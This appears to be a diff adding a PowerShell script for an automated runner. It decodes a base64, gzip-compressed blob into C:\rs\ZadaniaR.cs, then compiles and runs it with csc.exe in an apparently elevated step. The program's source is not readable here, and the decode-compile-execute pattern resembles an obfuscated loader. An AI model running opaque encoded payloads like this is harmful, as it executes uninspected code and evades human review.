@@ -1,0 +1,9 @@
+bez-zrzutu
+limit 200
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\ZadaniaR.cs') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICPJ9N2sCA1phZGFuaWFSLmNzAJ1WW2/bNhR+z6840BOFqGrS7mGokxVpLoUHxytiAwWa5IGRjmzOMumQtJ0083/fOaSkOF6CDQsc2+K5fec7F/r9e/gpS6mVtDk+IHwCP0UosVJaeWW0A1OBrGvw0s0c0BuWUBkLd49wmMGHDH7J4FcysihLUl6hDR6cnCOYuz+x8G5v6ZSewOjReZz3YPspPzV1TTocKf+KGq0qdjTOlJxo47wq3I7kCqvGdkcwDmjooLe3WN7VqgDnJTmAopbOwY+Y8BU87UEriVDhK3rRfDUZySx71Sk8gUW/tBoMofTjxwWKNO/rlZnhJc7v0AqdwRelOehFLSecjP9mzQKtf8xAL+s6Y4/8Je3B5h+BT4njVyJnsJBWzl2jdn0L8v+AaYV+asotNPJVKH2isIVCekp7UFtB67eCJmyY/DsN9NK4fs7oCRRsXiJZGVXChalLctsgqTIYKOeP4uNvDMswqkYc2/M48ki6CYPkMwJ0SM45i4LlRlOL+nxs+tp//CC44MGWTE7NUvskJW1ucBESJ5NDsoajY6DGVPv7aYicn5SlCEQ1xorNWqi7QGImDOWggVK9haX6D0CqFknDUMBRBRBZ5CWS+bL32culVFowa01/Vco6T565MFvBLB0d9OjjCD7SB4ciGcpiGuUzcsY1DMXb2gIbdj3yZrGWnnSZhu4pH3lp/RDX4pkotyKNE5rglfTG5qcUwmNfE2BdoOAea3vtwpo59dGkfyaSUTHFclljPkK7UgUGogLdbhXI05qcJ3T4omF4iR2Hzts+ZjQNjc8uupJRxZKbm4RolWFuS0OUItQqsOby81ouHJZUQS/rS1WTAAujS9pUkWFiaGJ8E7c5Ild5qPBt7AWND6zxjsobFxcZtSbNwey2R/Xkv65G97FG91SjGX1wjZ7AX9/fvrAUJdY4IVZD1UMj9WA9VZSEENxT1Hloa1PQWqdpLizOUXthsQqw0pTcd3hDBPv4PHQlOeCmJY1rdUtcnXX3BtNPmdPxrs436adJCvuQ/JXQO8v4n/ZSchIvAua7nYFX9cZWTSY8UG8pdsHOtaSClW+JB9L5q6Ueqzky4A0UoXHF+UOBC8YCyEl3iSRfBidnwG5wawsO+a4j/0EgkHike+zZxXGcL/hMRpfonJzwNbur1ooCjE1YiFzNODYinHYzGGsLDzyGVJWH/HfDc932SDPcbjnnJg0PUSO50dTRlA1voQpEM/4RX9ptAzLs8XJyhobsu1UeB0qjmIUcaZhnZv0pzIAMGfM3moBRCCSSg0h2Blb+xHnQ6AZle0SCtzltrfD7I+h1ncY8BvjHDajPkCREWgL94fC8DcCVNevIOmnno0WtvGj3UqhVApsMIrIg/WMRf2oMjcY0H6Ce+Cm8oxsiENzccAehBHt/A/bll4YbCQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\ZadaniaR.cs'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\ZadaniaR.cs').Length
+XX
+psu! <<XX
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /nologo /optimize+ /out:C:\rs\zadaniar.exe C:\rs\ZadaniaR.cs; C:\rs\zadaniar.exe
+XX
